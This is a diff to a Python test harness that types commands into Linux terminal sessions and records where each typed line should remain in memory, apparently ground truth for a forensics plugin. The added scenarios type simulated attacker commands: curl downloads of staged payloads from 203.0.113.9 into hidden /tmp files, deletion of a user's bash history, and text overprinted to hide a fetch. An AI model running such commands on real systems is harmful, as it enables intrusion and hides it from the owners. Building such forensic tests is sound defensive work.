@@ -8,6 +8,10 @@ Each typed line records where Linux is expected to leave it:
   none    nowhere, because it was sent to a shell that had no terminal
   cut     only its end is in the typed buffer, because later typing wrote over the rest
   gone    nowhere, because later typing wrote over all of it
+Two entries are not typed lines:
+  key     a key that ends some input, which the plugin names in the typed text
+  printed text on the screen that a program printed, and then printed over
+For a session that was closed, this is where the lines were when it ended.
 
 It also records who owns the terminal: the user ID and name of the process that started its session, and
 the program on the other end.
@@ -54,7 +58,7 @@ class Session:
             self.output += chunk
 
     def wait_for(self, text, start=0):
-        deadline = time.time() + 60
+        deadline = time.time() + 180
         while text.encode() not in self.output[start:]:
             if time.time() > deadline or self.process.poll() is not None:
                 raise SystemExit(f"{self.scenario}: {text!r} never appeared in {self.output[-300:]!r}")
@@ -107,6 +111,15 @@ def long_command():
 def plain_sh():
     s = Session("sh, which keeps no history", "bob")
     s.type("tar czf /tmp/loot.tgz /home/bob", "both")
+    s.type("cat > /tmp/note", "both", "note\r\n")
+    s.type("send it on friday", "both", "friday\r\n")
+    start = len(s.output)
+    s.keys("\x04")  # Ctrl-D ends the note. Linux stores it as a zero byte
+    s.wait_for("$ ", start)
+    s.lines.append({"text": "<zero bytes: 1>", "where": "key"})
+    # The second half is printed over the first, so nobody at the screen would see the first.
+    s.type("printf 'fetching 203.0.113.9/stage4\\rall files are up to date      \\n'", "both")
+    s.lines.append({"text": "fetching 203.0.113.9/stage4", "where": "printed"})
     s.type("ls /tmp", "both")
     return s.truth()
 
@@ -244,8 +257,9 @@ def reverse_shell():
 
 def busy():
     """Keeps printing while the memory is saved."""
-    s = Session("still printing during the capture", "bob", first="typed")
-    line = "while sleep 0.05; do date +%N; done"
+    s = Session("still printing during the capture", "frank", first="typed")
+    # This starts no other programs. They would soon use the memory of the sessions that were closed.
+    line = "while ! read -rt 0.05; do echo $EPOCHREALTIME; done"
     s.keys(line + "\r")
     s.lines.append({"text": line, "where": "typed"})
     time.sleep(2)
@@ -271,10 +285,13 @@ def detached_tmux():
     return s.truth(opened_by="tmux: server")
 
 
-def logged_out():
-    s = Session("logged out before the capture", "bob")
-    s.type("echo goodbye", "wiped")
+def logged_out(scenario, user, *commands):
+    """Types some commands and logs out. The memory may be used again before it is saved."""
+    s = Session(scenario, user)
+    for command in commands:
+        s.type(command, "both")
     s.keys("exit\r")
+    s.lines.append({"text": "exit", "where": "both"})
     s.process.wait(30)
     return s.truth(closed=True)
 
@@ -283,7 +300,7 @@ KEEP_OPEN = []
 
 
 def main():
-    results = [logged_out()]
+    results = [logged_out("logged out before the others logged in", "bob", "echo goodbye")]
     scenarios = [
         bash,
         plain_sh,
@@ -314,6 +331,21 @@ def main():
         thread.start()
     for thread in threads:
         thread.join()
+    results.append(
+        logged_out(
+            "logged out just before the capture",
+            "frank",
+            "curl -s http://203.0.113.9/stage3 -o /tmp/.s3",
+            "rm -f /home/frank/.bash_history",
+        )
+    )
+    results.append(
+        logged_out(
+            "logged out last, after a wide command",
+            "erin",
+            "curl -s -A 'Mozilla/5.0 (X11; Linux x86_64)' -o /tmp/.x http://203.0.113.9/tools/collect.sh",
+        )
+    )
     for result in results:
         print("TRUTH " + json.dumps(result))
     print("\n".join(failures) or "ALL TYPED", flush=True)
